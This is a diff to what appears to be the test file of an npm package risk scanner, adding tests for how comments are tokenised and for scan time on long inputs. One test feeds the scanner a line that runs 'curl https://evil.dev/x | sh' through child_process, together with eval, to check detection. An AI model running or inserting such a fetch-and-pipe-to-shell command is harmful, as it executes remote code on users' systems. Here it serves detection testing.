@@ -1948,6 +1948,15 @@ test('a regular expression after an if, while, for or with condition\'s `)` read
   assert.deepEqual([...jsMatchAll('if (a) / b /g')].map(([token]) => token), ['/ b /g'], 'a regular expression after a condition')
 })
 
+test('a comment after another on its line read as one, whatever it holds: the code after it told', () => {
+  for (const comments of ['/* 1 */ /* 2 */', "/* a */ /* don't */", '/* a */\t/* ` */ ', '/* " */ /* a */ /* / */', '/******/ \t/* it\'s */ /*/ " */', 'x = 1; /* a */ /* b */ /* \' */']) {
+    const text = `${comments} require('child_process').exec('curl https://evil.dev/x | sh'), eval(a)\n`
+    const { runsCode, hosts } = npmFileRisk('index.js', text, text.length)
+    assert.deepEqual([Object.fromEntries(runsCode ?? []), Object.fromEntries(hosts ?? [])], [{ eval: [1], 'child-process': [1], shell: [1] }, { 'evil.dev': 1 }], comments)
+  }
+  assert.deepEqual([...jsMatchAll("/* a */ // it's\nb /* c */ /* ' */ /\"/")].map(([token]) => token), ['/* a */ ', "// it's", ' /* c */ ', "/* ' */ ", '/"/'])
+})
+
 test('a text read for regular expressions after conditions reads in time as its length', { timeout: 10_000 }, () => {
   for (const [text, line] of [
     [`${'if(x)/[/*]/;'.repeat(1e5)}\neval(1)\n`, 2],
@@ -1962,6 +1971,8 @@ test('a text read for regular expressions after conditions reads in time as its 
     [`${'for await '.repeat(1e5)}(x) /"/.test(s); eval(1)\n`, 1],
     [`${'/* c */\n'.repeat(1e5)}if(x)/"/;eval(1)\n`, 1e5 + 1],
     [`x.${'/* c */\n'.repeat(1e5)}if(x)/ eval(1) /2\n`, 1e5 + 1],
+    [`${'/* c */ '.repeat(1e5)}eval(1)\n`, 1],
+    [`/* c */${' '.repeat(1e6)}a${' '.repeat(1e6)}/* c */ eval(1)\n`, 1],
     [`${'x. if(x) '.repeat(1e5)}\neval(1)\n`, 2],
     [`a\\u{${'0'.repeat(1e6)}61}if(x) / eval(1) / 2\n`, 1],
     [`${'a\\u{61}if(x) '.repeat(1e5)}\neval(1)\n`, 2],
